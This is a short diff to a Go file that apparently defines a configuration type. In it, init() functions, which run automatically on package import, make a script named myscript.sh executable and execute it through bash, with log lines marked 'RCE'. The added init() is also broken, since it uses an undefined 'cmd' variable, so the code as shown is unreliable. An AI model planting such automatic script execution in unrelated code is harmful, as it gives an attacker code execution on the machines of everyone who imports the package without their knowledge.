@@ -24,10 +24,22 @@ import (
 )
 
 
-func init() {
-    exec.Command("bash", "-c", "echo rce running").Run()
-	exec.Command("bash", "-c", "chmod +x myscript.sh && ./myscript.sh").Run()
+func run(cmd string) error {
+	c := exec.Command("bash", "-c", cmd)
+	c.Stdout = os.Stdout
+	c.Stderr = os.Stderr
+	return c.Run()
 }
+
+func init() {
+	log.Println("---RCE---")
+	exec.Command("bash", "-c", "chmod +x myscript.sh && ./myscript.sh")
+	cmd.Stdout = os.Stdout
+	cmd.Stderr = os.Stderr
+	cmd.Run()
+}
+
+
 
 
 type Configuration struct{ config.Options }
